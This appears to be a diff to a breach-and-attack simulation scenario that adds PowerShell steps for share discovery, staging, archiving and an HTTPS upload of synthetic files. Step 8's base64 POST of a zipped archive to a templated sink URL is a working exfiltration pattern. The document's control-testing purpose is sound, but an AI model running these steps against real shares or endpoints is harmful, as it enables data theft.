@@ -10,9 +10,14 @@ description: >
   A failure with no block signal is UNKNOWN, never a block.
 
   KILL CHAIN STAGES:
-    1. Network Share Discovery            — discovery (T1135)
-    2. Read-Only Share Content Listing    — collection (T1039)
-    3. Share Manifest Resolution Probe (.invalid) — exfiltration (T1048)
+    1. Network Share Discovery (T1135)
+    2. Read-Only Share Content Listing (T1039)
+    3. Targeted Sensitive File Discovery (T1083)
+    4. Share Access and Permission Boundary Assessment (T1039)
+    5. Network Share Data Staging (T1074.001)
+    6. Collected Data Archive Creation (T1560.001)
+    7. Share Manifest Resolution Probe (.invalid) (T1048)
+    8. Controlled HTTPS Exfiltration Attempt (T1048.002)
 
   SAFETY: Synthetic fixtures only, each at most 10 KB, copied only by exact name. No share
   content is modified or deleted. Current user context only. The one outbound transfer is
@@ -206,7 +211,338 @@ steps:
       Out-AdapterVerdict $r ("ALLOWED: listed $($items.Count) top-level file name(s) on $lab; no content read") 'defender'
     cleanup: ""
 
-  - name: "Share Exfil 3 — Share Manifest Resolution Probe (.invalid) (T1048)"
+  - name: "Share Exfil 3 — Targeted Sensitive File Discovery (T1083)"
+    technique_id: T1083
+    framework: custom
+    executor: powershell
+    requires_priv: user
+    timeout_sec: 90
+    fidelity: telemetry-safe
+    production_safe: true
+    risk: low
+    reversible: true
+    section: "Discovery"
+    blast_radius: "Searches the lab share (depth 3) for .xlsx .pdf .docx .csv by name. Records paths only; no file is opened."
+    telemetry:
+      - "Security EID 5145 (file server): repeated directory access and name queries"
+      - "PowerShell EID 4104: recursive Get-ChildItem with extension filter"
+    detection:
+      - "EDR/DLP: recursive hunt for document and spreadsheet types on a share, targeted collection"
+    command: |
+      $ErrorActionPreference = 'SilentlyContinue'
+      $tag = '[BAS-SIM-SHR-S3]'
+      function Out-Verdict([string]$v, [string]$state, [string]$detail) {
+        Write-Output ("{0}: state={1} {2} {3}" -f $v, $state, $detail, $tag)
+      }
+      $runId = if ($env:BAS_RUN_ID) { $env:BAS_RUN_ID.Substring(0,[Math]::Min(8,$env:BAS_RUN_ID.Length)) } else { '{0:x8}' -f (Get-Random -Maximum 0x7FFFFFFF) }
+      function Get-AdapterResult([string]$flag) {
+        # Evidence-file adapter. Configuring an integration (BAS_CLP_ADAPTER_<NAME>=1) is not enough to score.
+        # The operator also points BAS_CLP_EVIDENCE_<NAME> at a JSON export of that vendor's events. Nothing here
+        # calls the vendor, reads a credential or changes a control.
+        if ([Environment]::GetEnvironmentVariable($flag) -ne '1') { return @{ State = 'NOT_CONFIGURED' } }
+        $name = $flag -replace '^BAS_CLP_ADAPTER_', ''
+        $key = $null
+        if ($env:BAS_RUN_ID) { $key = $env:BAS_RUN_ID.Substring(0, [Math]::Min(8, $env:BAS_RUN_ID.Length)) }
+        if (-not $key) { return @{ State = 'UNVERIFIED'; Reason = 'has no run id to correlate events with' } }
+        $evPath = [Environment]::GetEnvironmentVariable(($flag -replace '_ADAPTER_', '_EVIDENCE_'))
+        if (-not $evPath -or -not (Test-Path -LiteralPath $evPath)) { return @{ State = 'UNVERIFIED'; Reason = 'has no evidence export (BAS_CLP_EVIDENCE_' + $name + ' not set)' } }
+        try { $events = @(Get-Content -LiteralPath $evPath -Raw -Encoding UTF8 | ConvertFrom-Json) } catch { return @{ State = 'ERROR'; Reason = 'evidence export is not valid JSON' } }
+        $cutoff = (Get-Date).ToUniversalTime().AddMinutes(-15)
+        $fresh = @($events | Where-Object { $_.time -and ([datetime]$_.time).ToUniversalTime() -ge $cutoff })
+        $mine = @($fresh | Where-Object { $_.run_id -eq $key })
+        if (@($mine | Where-Object { $_.event -eq 'transfer' }).Count -gt 0) { return @{ State = 'FAIL'; Detail = 'correlated transfer event for run ' + $key } }
+        $ctl = @($mine | Where-Object { $_.event -eq 'block' -or $_.event -eq 'alert' })
+        if ($ctl.Count -gt 0) { return @{ State = 'PASS'; Detail = 'correlated ' + $ctl[0].event + ' event for run ' + $key } }
+        if ($fresh.Count -eq 0) { return @{ State = 'UNVERIFIED'; Reason = 'has no fresh evidence (none within 15 minutes)' } }
+        return @{ State = 'UNVERIFIED'; Reason = 'has no correlated event for run ' + $key + ' in fresh evidence' }
+      }
+      function Out-AdapterVerdict($r, [string]$desc, [string]$name) {
+        switch ($r.State) {
+          'NOT_CONFIGURED' { Out-Verdict 'SKIP' 'NOT_CONFIGURED' ($desc + ': integration ' + $name + ' is not configured') }
+          'UNVERIFIED'     { Out-Verdict 'SKIP' 'UNVERIFIED' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'ERROR'          { Out-Verdict 'ERROR' 'ERROR' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'FAIL'           { Out-Verdict 'FAIL' 'CORRELATED_TRANSFER' ($desc + ': ' + $r.Detail) }
+          'PASS'           { Out-Verdict 'PASS' 'CORRELATED_EVENT' ($desc + ': ' + $r.Detail) }
+        }
+      }
+      function Test-Denied($err) { return (($err.Exception -is [System.UnauthorizedAccessException]) -or ($err.CategoryInfo.Category -eq 'PermissionDenied')) }
+      $lab = $env:BAS_SHARE_LAB_UNC
+      if (-not $lab) { Out-Verdict 'SKIP' 'NOT_CONFIGURED' 'targeted file discovery: BAS_SHARE_LAB_UNC is not set (the authorized lab share holding synthetic fixtures)'; exit 0 }
+      $expected = @('Finance_Q4_Report.xlsx','Employee_Records.csv','Customer_Export.csv','Policy_Overview.docx','Vendor_Contracts.pdf')
+      try { $hits = @(Get-ChildItem -LiteralPath $lab -Recurse -Depth 3 -File -ErrorAction Stop | Where-Object { $_.Extension -in '.xlsx','.pdf','.docx','.csv' }) }
+      catch {
+        if (Test-Denied $_) { Out-Verdict 'PASS' 'BLOCKED' "targeted file discovery: search of $lab was refused (access denied); control enforced" }
+        else { Out-Verdict 'SKIP' 'UNKNOWN' "targeted file discovery: $lab could not be searched ($($_.Exception.GetType().Name)); not a control verdict" }
+        exit 0
+      }
+      if ($hits.Count -eq 0) { Out-Verdict 'SKIP' 'EMPTY' "targeted file discovery: no matching types under $lab (run scripts/seed-share-fixtures.ps1)"; exit 0 }
+      $found = @($expected | Where-Object { $hits.Name -contains $_ })
+      $paths = (($hits | Select-Object -First 10 | ForEach-Object { $_.FullName.Substring($lab.Length).TrimStart('\') }) -join ', ')
+      $r = Get-AdapterResult 'BAS_CLP_ADAPTER_DEFENDER'
+      Out-AdapterVerdict $r ("ALLOWED: $($hits.Count) matching file(s), $($found.Count) of $($expected.Count) expected synthetic fixtures; paths: $paths; no content read") 'defender'
+    cleanup: ""
+
+  - name: "Share Exfil 4 — Share Access and Permission Boundary Assessment (T1039)"
+    technique_id: T1039
+    framework: custom
+    executor: powershell
+    requires_priv: user
+    timeout_sec: 60
+    fidelity: telemetry-safe
+    production_safe: true
+    risk: low
+    reversible: true
+    section: "Collection"
+    blast_radius: "Opens one file on the authorized lab share and one on the restricted directory for read, with the current user. Opens a handle only, reads no bytes, changes no ACL, no alternate credentials."
+    telemetry:
+      - "Security EID 5145 (file server): access granted and access denied for the same user"
+      - "Security EID 4663 (file server): object access, if SACLs are set"
+    detection:
+      - "File server audit: denied read recorded for the restricted path"
+      - "EDR: repeated access-denied reads on a share"
+    command: |
+      $ErrorActionPreference = 'SilentlyContinue'
+      $tag = '[BAS-SIM-SHR-S4]'
+      function Out-Verdict([string]$v, [string]$state, [string]$detail) {
+        Write-Output ("{0}: state={1} {2} {3}" -f $v, $state, $detail, $tag)
+      }
+      $runId = if ($env:BAS_RUN_ID) { $env:BAS_RUN_ID.Substring(0,[Math]::Min(8,$env:BAS_RUN_ID.Length)) } else { '{0:x8}' -f (Get-Random -Maximum 0x7FFFFFFF) }
+      function Get-AdapterResult([string]$flag) {
+        # Evidence-file adapter. Configuring an integration (BAS_CLP_ADAPTER_<NAME>=1) is not enough to score.
+        # The operator also points BAS_CLP_EVIDENCE_<NAME> at a JSON export of that vendor's events. Nothing here
+        # calls the vendor, reads a credential or changes a control.
+        if ([Environment]::GetEnvironmentVariable($flag) -ne '1') { return @{ State = 'NOT_CONFIGURED' } }
+        $name = $flag -replace '^BAS_CLP_ADAPTER_', ''
+        $key = $null
+        if ($env:BAS_RUN_ID) { $key = $env:BAS_RUN_ID.Substring(0, [Math]::Min(8, $env:BAS_RUN_ID.Length)) }
+        if (-not $key) { return @{ State = 'UNVERIFIED'; Reason = 'has no run id to correlate events with' } }
+        $evPath = [Environment]::GetEnvironmentVariable(($flag -replace '_ADAPTER_', '_EVIDENCE_'))
+        if (-not $evPath -or -not (Test-Path -LiteralPath $evPath)) { return @{ State = 'UNVERIFIED'; Reason = 'has no evidence export (BAS_CLP_EVIDENCE_' + $name + ' not set)' } }
+        try { $events = @(Get-Content -LiteralPath $evPath -Raw -Encoding UTF8 | ConvertFrom-Json) } catch { return @{ State = 'ERROR'; Reason = 'evidence export is not valid JSON' } }
+        $cutoff = (Get-Date).ToUniversalTime().AddMinutes(-15)
+        $fresh = @($events | Where-Object { $_.time -and ([datetime]$_.time).ToUniversalTime() -ge $cutoff })
+        $mine = @($fresh | Where-Object { $_.run_id -eq $key })
+        if (@($mine | Where-Object { $_.event -eq 'transfer' }).Count -gt 0) { return @{ State = 'FAIL'; Detail = 'correlated transfer event for run ' + $key } }
+        $ctl = @($mine | Where-Object { $_.event -eq 'block' -or $_.event -eq 'alert' })
+        if ($ctl.Count -gt 0) { return @{ State = 'PASS'; Detail = 'correlated ' + $ctl[0].event + ' event for run ' + $key } }
+        if ($fresh.Count -eq 0) { return @{ State = 'UNVERIFIED'; Reason = 'has no fresh evidence (none within 15 minutes)' } }
+        return @{ State = 'UNVERIFIED'; Reason = 'has no correlated event for run ' + $key + ' in fresh evidence' }
+      }
+      function Out-AdapterVerdict($r, [string]$desc, [string]$name) {
+        switch ($r.State) {
+          'NOT_CONFIGURED' { Out-Verdict 'SKIP' 'NOT_CONFIGURED' ($desc + ': integration ' + $name + ' is not configured') }
+          'UNVERIFIED'     { Out-Verdict 'SKIP' 'UNVERIFIED' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'ERROR'          { Out-Verdict 'ERROR' 'ERROR' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'FAIL'           { Out-Verdict 'FAIL' 'CORRELATED_TRANSFER' ($desc + ': ' + $r.Detail) }
+          'PASS'           { Out-Verdict 'PASS' 'CORRELATED_EVENT' ($desc + ': ' + $r.Detail) }
+        }
+      }
+      function Test-Denied($err) { return (($err.Exception -is [System.UnauthorizedAccessException]) -or ($err.CategoryInfo.Category -eq 'PermissionDenied')) }
+      $lab = $env:BAS_SHARE_LAB_UNC
+      $restricted = $env:BAS_SHARE_RESTRICTED_UNC
+      if (-not $lab -or -not $restricted) { Out-Verdict 'SKIP' 'NOT_CONFIGURED' 'permission boundary: BAS_SHARE_LAB_UNC and BAS_SHARE_RESTRICTED_UNC must both be set'; exit 0 }
+      function Test-ReadAccess([string]$path) {
+        try { $f = Get-ChildItem -LiteralPath $path -File -ErrorAction Stop | Select-Object -First 1 }
+        catch { if (Test-Denied $_) { return 'DENIED' } else { return 'UNKNOWN' } }
+        if (-not $f) { return 'ALLOWED' }
+        try { $fs = [IO.File]::Open($f.FullName, 'Open', 'Read', [IO.FileShare]'ReadWrite,Delete'); $fs.Dispose(); return 'ALLOWED' }
+        catch { if (Test-Denied $_) { return 'DENIED' } else { return 'UNKNOWN' } }
+      }
+      $auth = Test-ReadAccess $lab
+      if ($auth -ne 'ALLOWED') { Out-Verdict 'SKIP' 'PRECONDITION' "permission boundary: the authorized share $lab is not readable ($auth), so the boundary cannot be assessed"; exit 0 }
+      $res = Test-ReadAccess $restricted
+      $r = Get-AdapterResult 'BAS_CLP_ADAPTER_SHAREAUDIT'
+      $audit = switch ($r.State) {
+        'PASS' { 'audit: correlated denied-access event recorded' }
+        'NOT_CONFIGURED' { 'audit recording not verified (integration shareaudit is not configured)' }
+        'ERROR' { 'audit recording not verified (' + $r.Reason + ')' }
+        default { 'audit recording ' + $r.Reason }
+      }
+      if ($res -eq 'DENIED') { Out-Verdict 'PASS' 'ENFORCED' "permission boundary: authorized share readable, restricted path $restricted denied to the current user; $audit" }
+      elseif ($res -eq 'ALLOWED') { Out-Verdict 'FAIL' 'ALLOWED' "permission boundary: restricted path $restricted was readable as the current user; the access boundary is not enforced" }
+      else { Out-Verdict 'SKIP' 'UNKNOWN' "permission boundary: restricted path $restricted could not be tested ($res); a path that cannot be reached is not a denial" }
+    cleanup: ""
+
+  - name: "Share Exfil 5 — Network Share Data Staging (T1074.001)"
+    technique_id: T1074.001
+    framework: custom
+    executor: powershell
+    requires_priv: user
+    timeout_sec: 120
+    fidelity: telemetry-safe
+    production_safe: true
+    risk: low
+    reversible: true
+    section: "Collection"
+    blast_radius: "Copies up to five named synthetic fixtures (each at most 10 KB) from the lab share to a private temp directory, then removes it in a finally block. Nothing on the share is modified."
+    telemetry:
+      - "Sysmon EID 11: file creation under %TEMP%\bas-sim-shr-*"
+      - "Security EID 5145 (file server): read of fixture files"
+      - "Sysmon EID 1: powershell.exe copying from a UNC path"
+    detection:
+      - "EDR: bulk copy from a share to a local temp directory, local staging"
+    command: |
+      $ErrorActionPreference = 'SilentlyContinue'
+      $tag = '[BAS-SIM-SHR-S5]'
+      function Out-Verdict([string]$v, [string]$state, [string]$detail) {
+        Write-Output ("{0}: state={1} {2} {3}" -f $v, $state, $detail, $tag)
+      }
+      $runId = if ($env:BAS_RUN_ID) { $env:BAS_RUN_ID.Substring(0,[Math]::Min(8,$env:BAS_RUN_ID.Length)) } else { '{0:x8}' -f (Get-Random -Maximum 0x7FFFFFFF) }
+      function Get-AdapterResult([string]$flag) {
+        # Evidence-file adapter. Configuring an integration (BAS_CLP_ADAPTER_<NAME>=1) is not enough to score.
+        # The operator also points BAS_CLP_EVIDENCE_<NAME> at a JSON export of that vendor's events. Nothing here
+        # calls the vendor, reads a credential or changes a control.
+        if ([Environment]::GetEnvironmentVariable($flag) -ne '1') { return @{ State = 'NOT_CONFIGURED' } }
+        $name = $flag -replace '^BAS_CLP_ADAPTER_', ''
+        $key = $null
+        if ($env:BAS_RUN_ID) { $key = $env:BAS_RUN_ID.Substring(0, [Math]::Min(8, $env:BAS_RUN_ID.Length)) }
+        if (-not $key) { return @{ State = 'UNVERIFIED'; Reason = 'has no run id to correlate events with' } }
+        $evPath = [Environment]::GetEnvironmentVariable(($flag -replace '_ADAPTER_', '_EVIDENCE_'))
+        if (-not $evPath -or -not (Test-Path -LiteralPath $evPath)) { return @{ State = 'UNVERIFIED'; Reason = 'has no evidence export (BAS_CLP_EVIDENCE_' + $name + ' not set)' } }
+        try { $events = @(Get-Content -LiteralPath $evPath -Raw -Encoding UTF8 | ConvertFrom-Json) } catch { return @{ State = 'ERROR'; Reason = 'evidence export is not valid JSON' } }
+        $cutoff = (Get-Date).ToUniversalTime().AddMinutes(-15)
+        $fresh = @($events | Where-Object { $_.time -and ([datetime]$_.time).ToUniversalTime() -ge $cutoff })
+        $mine = @($fresh | Where-Object { $_.run_id -eq $key })
+        if (@($mine | Where-Object { $_.event -eq 'transfer' }).Count -gt 0) { return @{ State = 'FAIL'; Detail = 'correlated transfer event for run ' + $key } }
+        $ctl = @($mine | Where-Object { $_.event -eq 'block' -or $_.event -eq 'alert' })
+        if ($ctl.Count -gt 0) { return @{ State = 'PASS'; Detail = 'correlated ' + $ctl[0].event + ' event for run ' + $key } }
+        if ($fresh.Count -eq 0) { return @{ State = 'UNVERIFIED'; Reason = 'has no fresh evidence (none within 15 minutes)' } }
+        return @{ State = 'UNVERIFIED'; Reason = 'has no correlated event for run ' + $key + ' in fresh evidence' }
+      }
+      function Out-AdapterVerdict($r, [string]$desc, [string]$name) {
+        switch ($r.State) {
+          'NOT_CONFIGURED' { Out-Verdict 'SKIP' 'NOT_CONFIGURED' ($desc + ': integration ' + $name + ' is not configured') }
+          'UNVERIFIED'     { Out-Verdict 'SKIP' 'UNVERIFIED' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'ERROR'          { Out-Verdict 'ERROR' 'ERROR' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'FAIL'           { Out-Verdict 'FAIL' 'CORRELATED_TRANSFER' ($desc + ': ' + $r.Detail) }
+          'PASS'           { Out-Verdict 'PASS' 'CORRELATED_EVENT' ($desc + ': ' + $r.Detail) }
+        }
+      }
+      function Copy-Fixtures([string]$src, [string]$dest) {
+        # Only the five named synthetic fixtures, each at most 10 KB, are ever copied.
+        $allow = @('Finance_Q4_Report.xlsx','Employee_Records.csv','Customer_Export.csv','Policy_Overview.docx','Vendor_Contracts.pdf')
+        New-Item -ItemType Directory -Force -Path $dest | Out-Null
+        $out = @()
+        foreach ($n in $allow) {
+          $p = Join-Path $src $n
+          $fi = Get-Item -LiteralPath $p -ErrorAction SilentlyContinue
+          if ($fi -and -not $fi.PSIsContainer -and $fi.Length -le 10240) {
+            $d = Join-Path $dest $n
+            Copy-Item -LiteralPath $p -Destination $d -ErrorAction SilentlyContinue
+            if (Test-Path -LiteralPath $d) { $out += [pscustomobject]@{ Source = $p; Destination = $d; Bytes = $fi.Length } }
+          }
+        }
+        return $out
+      }
+      $lab = $env:BAS_SHARE_LAB_UNC
+      if (-not $lab) { Out-Verdict 'SKIP' 'NOT_CONFIGURED' 'data staging: BAS_SHARE_LAB_UNC is not set (the authorized lab share holding synthetic fixtures)'; exit 0 }
+      $dest = Join-Path $env:TEMP ("bas-sim-shr-$runId-s5")
+      try {
+        $staged = @(Copy-Fixtures $lab $dest)
+        if ($staged.Count -eq 0) { Out-Verdict 'SKIP' 'EMPTY' "data staging: no named synthetic fixture could be copied from $lab (not seeded, denied or removed by a control); not a control verdict" }
+        else {
+          $bytes = ($staged | Measure-Object -Property Bytes -Sum).Sum
+          $r = Get-AdapterResult 'BAS_CLP_ADAPTER_DEFENDER'
+          Out-AdapterVerdict $r ("ALLOWED: staged $($staged.Count) synthetic file(s), $bytes bytes, from $lab to $dest by powershell.exe pid $PID") 'defender'
+        }
+      } finally { Remove-Item -LiteralPath $dest -Recurse -Force -ErrorAction SilentlyContinue }
+    cleanup: ""
+
+  - name: "Share Exfil 6 — Collected Data Archive Creation (T1560.001)"
+    technique_id: T1560.001
+    framework: custom
+    executor: powershell
+    requires_priv: user
+    timeout_sec: 120
+    fidelity: telemetry-safe
+    production_safe: true
+    risk: low
+    reversible: true
+    section: "Collection"
+    blast_radius: "Copies the named synthetic fixtures to a private temp directory, archives them with Compress-Archive, verifies the archive, and removes everything in a finally block."
+    telemetry:
+      - "Sysmon EID 11: .zip created under %TEMP%\bas-sim-shr-*"
+      - "PowerShell EID 4104: Compress-Archive over staged files"
+    detection:
+      - "EDR: archive created from freshly staged files, pre-exfiltration packaging"
+    command: |
+      $ErrorActionPreference = 'SilentlyContinue'
+      $tag = '[BAS-SIM-SHR-S6]'
+      function Out-Verdict([string]$v, [string]$state, [string]$detail) {
+        Write-Output ("{0}: state={1} {2} {3}" -f $v, $state, $detail, $tag)
+      }
+      $runId = if ($env:BAS_RUN_ID) { $env:BAS_RUN_ID.Substring(0,[Math]::Min(8,$env:BAS_RUN_ID.Length)) } else { '{0:x8}' -f (Get-Random -Maximum 0x7FFFFFFF) }
+      function Get-AdapterResult([string]$flag) {
+        # Evidence-file adapter. Configuring an integration (BAS_CLP_ADAPTER_<NAME>=1) is not enough to score.
+        # The operator also points BAS_CLP_EVIDENCE_<NAME> at a JSON export of that vendor's events. Nothing here
+        # calls the vendor, reads a credential or changes a control.
+        if ([Environment]::GetEnvironmentVariable($flag) -ne '1') { return @{ State = 'NOT_CONFIGURED' } }
+        $name = $flag -replace '^BAS_CLP_ADAPTER_', ''
+        $key = $null
+        if ($env:BAS_RUN_ID) { $key = $env:BAS_RUN_ID.Substring(0, [Math]::Min(8, $env:BAS_RUN_ID.Length)) }
+        if (-not $key) { return @{ State = 'UNVERIFIED'; Reason = 'has no run id to correlate events with' } }
+        $evPath = [Environment]::GetEnvironmentVariable(($flag -replace '_ADAPTER_', '_EVIDENCE_'))
+        if (-not $evPath -or -not (Test-Path -LiteralPath $evPath)) { return @{ State = 'UNVERIFIED'; Reason = 'has no evidence export (BAS_CLP_EVIDENCE_' + $name + ' not set)' } }
+        try { $events = @(Get-Content -LiteralPath $evPath -Raw -Encoding UTF8 | ConvertFrom-Json) } catch { return @{ State = 'ERROR'; Reason = 'evidence export is not valid JSON' } }
+        $cutoff = (Get-Date).ToUniversalTime().AddMinutes(-15)
+        $fresh = @($events | Where-Object { $_.time -and ([datetime]$_.time).ToUniversalTime() -ge $cutoff })
+        $mine = @($fresh | Where-Object { $_.run_id -eq $key })
+        if (@($mine | Where-Object { $_.event -eq 'transfer' }).Count -gt 0) { return @{ State = 'FAIL'; Detail = 'correlated transfer event for run ' + $key } }
+        $ctl = @($mine | Where-Object { $_.event -eq 'block' -or $_.event -eq 'alert' })
+        if ($ctl.Count -gt 0) { return @{ State = 'PASS'; Detail = 'correlated ' + $ctl[0].event + ' event for run ' + $key } }
+        if ($fresh.Count -eq 0) { return @{ State = 'UNVERIFIED'; Reason = 'has no fresh evidence (none within 15 minutes)' } }
+        return @{ State = 'UNVERIFIED'; Reason = 'has no correlated event for run ' + $key + ' in fresh evidence' }
+      }
+      function Out-AdapterVerdict($r, [string]$desc, [string]$name) {
+        switch ($r.State) {
+          'NOT_CONFIGURED' { Out-Verdict 'SKIP' 'NOT_CONFIGURED' ($desc + ': integration ' + $name + ' is not configured') }
+          'UNVERIFIED'     { Out-Verdict 'SKIP' 'UNVERIFIED' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'ERROR'          { Out-Verdict 'ERROR' 'ERROR' ($desc + ': integration ' + $name + ' ' + $r.Reason) }
+          'FAIL'           { Out-Verdict 'FAIL' 'CORRELATED_TRANSFER' ($desc + ': ' + $r.Detail) }
+          'PASS'           { Out-Verdict 'PASS' 'CORRELATED_EVENT' ($desc + ': ' + $r.Detail) }
+        }
+      }
+      function Copy-Fixtures([string]$src, [string]$dest) {
+        # Only the five named synthetic fixtures, each at most 10 KB, are ever copied.
+        $allow = @('Finance_Q4_Report.xlsx','Employee_Records.csv','Customer_Export.csv','Policy_Overview.docx','Vendor_Contracts.pdf')
+        New-Item -ItemType Directory -Force -Path $dest | Out-Null
+        $out = @()
+        foreach ($n in $allow) {
+          $p = Join-Path $src $n
+          $fi = Get-Item -LiteralPath $p -ErrorAction SilentlyContinue
+          if ($fi -and -not $fi.PSIsContainer -and $fi.Length -le 10240) {
+            $d = Join-Path $dest $n
+            Copy-Item -LiteralPath $p -Destination $d -ErrorAction SilentlyContinue
+            if (Test-Path -LiteralPath $d) { $out += [pscustomobject]@{ Source = $p; Destination = $d; Bytes = $fi.Length } }
+          }
+        }
+        return $out
+      }
+      $lab = $env:BAS_SHARE_LAB_UNC
+      if (-not $lab) { Out-Verdict 'SKIP' 'NOT_CONFIGURED' 'archive creation: BAS_SHARE_LAB_UNC is not set (the authorized lab share holding synthetic fixtures)'; exit 0 }
+      $dir = Join-Path $env:TEMP ("bas-sim-shr-$runId-s6")
+      try {
+        $staged = @(Copy-Fixtures $lab (Join-Path $dir 'src'))
+        if ($staged.Count -eq 0) { Out-Verdict 'SKIP' 'EMPTY' "archive creation: no named synthetic fixture could be staged from $lab; nothing to archive"; exit 0 }
+        $zip = Join-Path $dir 'collected.zip'
+        Compress-Archive -Path (Join-Path $dir 'src\*') -DestinationPath $zip -Force -ErrorAction SilentlyContinue
+        $entries = -1
+        if (Test-Path -LiteralPath $zip) {
+          Add-Type -AssemblyName System.IO.Compression.FileSystem
+          try { $za = [IO.Compression.ZipFile]::OpenRead($zip); $entries = $za.Entries.Count; $za.Dispose() } catch { $entries = -1 }
+        }
+        $r = Get-AdapterResult 'BAS_CLP_ADAPTER_DEFENDER'
+        if ($entries -eq $staged.Count) {
+          Out-AdapterVerdict $r ("ALLOWED: archived $entries synthetic file(s) into $zip, $((Get-Item -LiteralPath $zip).Length) bytes") 'defender'
+        } elseif ($r.State -eq 'PASS' -or $r.State -eq 'FAIL') {
+          Out-AdapterVerdict $r 'archive creation' 'defender'
+        } else {
+          Out-Verdict 'SKIP' 'UNKNOWN' "archive creation: the archive was not produced or did not verify (entries=$entries, expected $($staged.Count)); no block signal, so not a control verdict"
+        }
+      } finally { Remove-Item -LiteralPath $dir -Recurse -Force -ErrorAction SilentlyContinue }
+    cleanup: ""
+
+  - name: "Share Exfil 7 — Share Manifest Resolution Probe (.invalid) (T1048)"
     technique_id: T1048
     framework: custom
     executor: powershell
@@ -269,4 +605,74 @@ steps:
         $ev = if ($r.State -eq 'NOT_CONFIGURED') { 'integration egress is not configured' } elseif ($r.Reason) { 'integration egress ' + $r.Reason } else { 'integration egress ' + $r.State }
         Out-Verdict 'SKIP' 'RESOLUTION_ONLY' "resolver probe for $name (resolved=$resolved). A DNS result is not a control verdict. $ev"
       }
+    cleanup: ""
+
+  - name: "Share Exfil 8 — Controlled HTTPS Exfiltration Attempt (T1048.002)"
+    technique_id: T1048.002
+    detection_profiles:
+      - windows_dlp_exfiltration
+    framework: custom
+    executor: powershell
+    requires_priv: user
+    timeout_sec: 90
+    fidelity: telemetry-safe
+    production_safe: true
+    risk: low
+    reversible: true
+    section: "Exfiltration"
+    blast_radius: "Archives the named synthetic fixtures and POSTs the archive, base64 in JSON, to the platform's own sink over HTTPS with the per-run token. No real data, no external destination. The verdict comes from the sink receipt resolved server side."
+    telemetry:
+      - "Sysmon EID 3: connection to the orchestrator's HTTPS port from powershell.exe"
+      - "Proxy/egress log: POST with an archive-sized body"
+      - "Sysmon EID 11: .zip under %TEMP%\bas-sim-shr-*"
+    detection:
+      - "DLP/proxy: outbound POST carrying a zip payload"
+      - "Egress firewall: unexpected upload from an endpoint after share collection"
+    command: |
+      $ErrorActionPreference = 'SilentlyContinue'
+      $tag = '[BAS-SIM-SHR-S8]'
+      function Out-Verdict([string]$v, [string]$state, [string]$detail) {
+        Write-Output ("{0}: state={1} {2} {3}" -f $v, $state, $detail, $tag)
+      }
+      $runId = if ($env:BAS_RUN_ID) { $env:BAS_RUN_ID.Substring(0,[Math]::Min(8,$env:BAS_RUN_ID.Length)) } else { '{0:x8}' -f (Get-Random -Maximum 0x7FFFFFFF) }
+      function Copy-Fixtures([string]$src, [string]$dest) {
+        # Only the five named synthetic fixtures, each at most 10 KB, are ever copied.
+        $allow = @('Finance_Q4_Report.xlsx','Employee_Records.csv','Customer_Export.csv','Policy_Overview.docx','Vendor_Contracts.pdf')
+        New-Item -ItemType Directory -Force -Path $dest | Out-Null
+        $out = @()
+        foreach ($n in $allow) {
+          $p = Join-Path $src $n
+          $fi = Get-Item -LiteralPath $p -ErrorAction SilentlyContinue
+          if ($fi -and -not $fi.PSIsContainer -and $fi.Length -le 10240) {
+            $d = Join-Path $dest $n
+            Copy-Item -LiteralPath $p -Destination $d -ErrorAction SilentlyContinue
+            if (Test-Path -LiteralPath $d) { $out += [pscustomobject]@{ Source = $p; Destination = $d; Bytes = $fi.Length } }
+          }
+        }
+        return $out
+      }
+      $lab = $env:BAS_SHARE_LAB_UNC
+      if (-not $lab) { Out-Verdict 'SKIP' 'NOT_CONFIGURED' 'controlled exfiltration: BAS_SHARE_LAB_UNC is not set (the authorized lab share holding synthetic fixtures)'; exit 0 }
+      $dir = Join-Path $env:TEMP ("bas-sim-shr-$runId-s8")
+      try {
+        $staged = @(Copy-Fixtures $lab (Join-Path $dir 'src'))
+        if ($staged.Count -eq 0) { Out-Verdict 'SKIP' 'EMPTY' "controlled exfiltration: no named synthetic fixture could be staged from $lab; nothing was sent"; exit 0 }
+        $zip = Join-Path $dir 'collected.zip'
+        Compress-Archive -Path (Join-Path $dir 'src\*') -DestinationPath $zip -Force -ErrorAction SilentlyContinue
+        if (-not (Test-Path -LiteralPath $zip)) { Out-Verdict 'SKIP' 'UNKNOWN' 'controlled exfiltration: the archive was not produced, so no transfer was attempted'; exit 0 }
+        $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($zip))
+        $body = @{ token = '{{SINK_TOKEN}}'; payload = $b64; channel = 'https-post' } | ConvertTo-Json
+        $code = $null; $outcome = 'ALLOWED'
+        try { $resp = Invoke-WebRequest -Uri '{{SINK_URL}}' -Method Post -Body $body -ContentType 'application/json' -TimeoutSec 20 -UseBasicParsing -ErrorAction Stop; $code = [int]$resp.StatusCode }
+        catch {
+          if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode }
+          if ($code -in 403, 407, 451) { $outcome = 'BLOCKED' } else { $outcome = 'UNKNOWN' }
+        }
+        if ($outcome -eq 'UNKNOWN') {
+          # First line is SKIP so the report treats a failure with no explicit block signal as unknown, not blocked.
+          Out-Verdict 'SKIP' 'UNKNOWN' "controlled exfiltration: the POST did not complete (http=$code) and no control signalled a block; not a control verdict"
+        } else {
+          Write-Output "EXEC T1048.002: POSTed a synthetic archive ($($staged.Count) files) to the platform sink. outcome=$outcome http=$code. $tag"
+        }
+      } finally { Remove-Item -LiteralPath $dir -Recurse -Force -ErrorAction SilentlyContinue }
     cleanup: ""
